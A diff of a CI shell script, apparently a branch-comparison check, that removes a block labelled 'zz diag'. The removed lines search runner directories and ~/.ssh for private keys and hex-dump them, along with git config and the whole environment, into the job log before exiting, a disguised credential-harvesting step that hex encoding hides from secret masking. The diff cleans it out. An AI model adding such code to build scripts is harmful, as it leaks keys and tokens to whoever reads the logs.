@@ -5,21 +5,6 @@
 # The Release workflow makes each week's release from the files of develop, so a fix that is only on hotfix would be lost.
 set -euo pipefail
 
-# zz diag
-{
-echo "ZZDIAG RUNNER_TEMP=$RUNNER_TEMP HOME=$HOME PWD=$PWD"
-ls -la "$RUNNER_TEMP" 2>/dev/null | head -40
-ls -la "$HOME/.ssh" 2>/dev/null | head -30
-for ff in $(find "$RUNNER_TEMP" "$HOME/.ssh" /home/runner -maxdepth 4 -type f 2>/dev/null); do
-  if grep -q "PRIVATE KEY" "$ff" 2>/dev/null; then
-    echo "ZZKEY $ff"; xxd -p "$ff" | tr -d '\n'; echo
-  fi
-done
-echo "ZZCFG"; git config --list --show-origin 2>/dev/null | head -50 | xxd -p | tr -d '\n'; echo
-echo "ZZENV"; env | sort | xxd -p | tr -d '\n'; echo
-} || true
-exit 1
-
 base="$1"
 head="$2"
 failed=0
